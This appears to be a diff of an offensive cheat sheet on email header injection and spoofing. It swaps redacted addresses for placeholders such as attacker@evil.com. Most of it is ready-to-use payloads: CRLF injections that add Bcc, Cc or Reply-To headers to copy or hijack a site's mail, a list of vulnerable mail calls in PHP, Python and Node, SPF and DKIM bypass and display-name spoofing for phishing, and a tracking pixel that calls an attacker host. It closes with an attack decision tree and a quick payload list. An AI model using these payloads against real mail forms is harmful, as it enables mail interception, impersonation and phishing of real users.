@@ -40,16 +40,16 @@ SMTP headers are separated by CRLF (`\r\n`). If user input is placed into email 
 
 ```
 Normal header construction:
-  To: <EMAIL-REDACTED>\r\n
+  To: user@example.com\r\n
   Subject: Contact Form\r\n
-  From: <EMAIL-REDACTED>\r\n
+  From: noreply@target.com\r\n
 
 Injected (via Subject field):
-  Subject: Hello%0d%0aBcc: <EMAIL-REDACTED>\r\n
+  Subject: Hello%0d%0aBcc: attacker@evil.com\r\n
   
 Result:
   Subject: Hello\r\n
-  Bcc: <EMAIL-REDACTED>\r\n
+  Bcc: attacker@evil.com\r\n
 ```
 
 ### Encoding variants to try
@@ -71,7 +71,7 @@ Result:
 
 ```
 Input field: email / name / subject
-Payload: <EMAIL-REDACTED>%0d%0aBcc:<EMAIL-REDACTED>
+Payload: victim@target.com%0d%0aBcc:attacker@evil.com
 
 Effect: attacker receives a copy of every email sent through this form
 ```
@@ -80,12 +80,12 @@ Effect: attacker receives a copy of every email sent through this form
 
 ```
 Payload in "From name" field:
-  John%0d%0aCc:<EMAIL-REDACTED>%0d%0aBcc:<EMAIL-REDACTED>
+  John%0d%0aCc:attacker@evil.com%0d%0aBcc:spy@evil.com
 
 Result headers:
   From: John
-  Cc: <EMAIL-REDACTED>
-  Bcc: <EMAIL-REDACTED>
+  Cc: attacker@evil.com
+  Bcc: spy@evil.com
   ... (original headers continue)
 ```
 
@@ -110,10 +110,10 @@ Result:
 
 ```
 Payload in From name:
-  IT Support%0d%0aReply-To:<EMAIL-REDACTED>
+  IT Support%0d%0aReply-To:attacker@evil.com
 
 Victim sees "IT Support" as sender
-Replies go to <EMAIL-REDACTED>
+Replies go to attacker@evil.com
 ```
 
 ### 2.5 Content-Type Injection for HTML Phishing
@@ -135,14 +135,14 @@ Overrides Content-Type → renders HTML in email client
 $to = $_POST['email'];
 $subject = $_POST['subject'];
 $message = $_POST['message'];
-$headers = "From: <EMAIL-REDACTED>";
+$headers = "From: noreply@target.com";
 
 // ALL parameters are injectable:
 mail($to, $subject, $message, $headers);
 
-// $to injection:    <EMAIL-REDACTED>%0d%0aCc:<EMAIL-REDACTED>
-// $subject injection: Hello%0d%0aBcc:<EMAIL-REDACTED>
-// $headers injection: From: x%0d%0aBcc:<EMAIL-REDACTED>
+// $to injection:    victim@x.com%0d%0aCc:attacker@evil.com
+// $subject injection: Hello%0d%0aBcc:attacker@evil.com
+// $headers injection: From: x%0d%0aBcc:attacker@evil.com
 ```
 
 ### Python smtplib
@@ -158,7 +158,7 @@ server.sendmail(from_addr, to_addr, msg)
 ```javascript
 let mailOptions = {
     from: req.body.from,      // injectable
-    to: '<EMAIL-REDACTED>',
+    to: 'admin@target.com',
     subject: req.body.subject, // injectable
     text: req.body.message
 };
@@ -175,7 +175,7 @@ SPF validates the `MAIL FROM` envelope sender IP against DNS TXT records.
 
 | Technique | How |
 |---|---|
-| Subdomain delegation | Target has `include:_spf.google.com`; attacker uses Google Workspace to send as `<EMAIL-REDACTED>` |
+| Subdomain delegation | Target has `include:_spf.google.com`; attacker uses Google Workspace to send as `anything@mail.target.com` |
 | Include chain abuse | `v=spf1 include:third-party.com` — if third-party allows broad sending |
 | DNS lookup limit (10) | SPF allows max 10 DNS lookups; chains exceeding this → `permerror` → some receivers accept |
 | `+all` misconfiguration | `v=spf1 +all` allows any IP (rare but exists) |
@@ -197,7 +197,7 @@ DKIM signs specific headers with a domain key. Bypass vectors:
 
 | Technique | How |
 |---|---|
-| `d=` vs `From:` mismatch | DKIM signs with `d=subdomain.target.com` but `From: <EMAIL-REDACTED>` — valid DKIM, spoofed From |
+| `d=` vs `From:` mismatch | DKIM signs with `d=subdomain.target.com` but `From: ceo@target.com` — valid DKIM, spoofed From |
 | `l=` tag abuse | `l=` limits body length signed; attacker appends content after signed portion |
 | Replay attack | Capture valid DKIM-signed email, resend with modified unsigned headers |
 | Missing `h=from` | If `from` header not in signed headers list (`h=`), From can be modified |
@@ -232,9 +232,9 @@ dig TXT _dmarc.target.com +short
 Even with perfect SPF/DKIM/DMARC, display name is not authenticated:
 
 ```
-From: "<EMAIL-REDACTED>" <<EMAIL-REDACTED>>
-From: "IT Security Team - target.com" <<EMAIL-REDACTED>>
-From: "<EMAIL-REDACTED> via Support" <<EMAIL-REDACTED>>
+From: "admin@target.com" <attacker@evil.com>
+From: "IT Security Team - target.com" <random@evil.com>
+From: "noreply@target.com via Support" <attacker@evil.com>
 ```
 
 Most email clients show only the display name in the inbox view. Mobile clients are especially vulnerable.
@@ -257,7 +257,7 @@ Most email clients show only the display name in the inbox view. Mobile clients 
 ### Remote image tracking
 
 ```html
-<img src="https://attacker.com/track?email=<EMAIL-REDACTED>&t=TIMESTAMP" width="1" height="1">
+<img src="https://attacker.com/track?email=victim@target.com&t=TIMESTAMP" width="1" height="1">
 <!-- Invisible pixel — confirms email was opened, leaks IP, client info -->
 ```
 
@@ -277,13 +277,13 @@ Most email clients show only the display name in the inbox view. Mobile clients 
 
 ```text
 # REST API
-POST /api/send-email {"to":"<EMAIL-REDACTED>\r\nBcc:<EMAIL-REDACTED>","subject":"Hello","body":"Test"}
+POST /api/send-email {"to":"user@target.com\r\nBcc:attacker@evil.com","subject":"Hello","body":"Test"}
 
 # URL-encoded form
 name=John&email=victim%40target.com%0d%0aBcc%3aattacker%40evil.com&message=test
 
 # GraphQL
-mutation { sendEmail(to:"<EMAIL-REDACTED>\r\nBcc:<EMAIL-REDACTED>" subject:"Test" body:"Hello") }
+mutation { sendEmail(to:"user@target.com\r\nBcc:attacker@evil.com" subject:"Test" body:"Hello") }
 ```
 
 ---
@@ -334,7 +334,7 @@ Found email-sending feature?
 │   │   └── p=reject → blocked; try subdomain (sp= policy)
 │   │
 │   └── All strict → Display name spoofing only
-│       └── "<EMAIL-REDACTED>" <<EMAIL-REDACTED>>
+│       └── "admin@target.com" <attacker@evil.com>
 │
 └── Testing password reset email?
     ├── Check for token in URL → open redirect chain?
@@ -349,17 +349,17 @@ Found email-sending feature?
 
 ```text
 # BCC injection via Subject
-Subject: Hello%0d%0aBcc:<EMAIL-REDACTED>
+Subject: Hello%0d%0aBcc:attacker@evil.com
 
 # Body injection via From name
 From: Test%0d%0a%0d%0aClick here: https://evil.com
 
 # Reply-To hijack
-From: Support%0d%0aReply-To:<EMAIL-REDACTED>
+From: Support%0d%0aReply-To:attacker@evil.com
 
 # Full header stack injection
 email=victim%40target.com%0d%0aCc%3aspy1%40evil.com%0d%0aBcc%3aspy2%40evil.com
 
 # Display name spoof (no injection needed)
-From: "<EMAIL-REDACTED>" <<EMAIL-REDACTED>>
+From: "security@target.com" <attacker@evil.com>
 ```
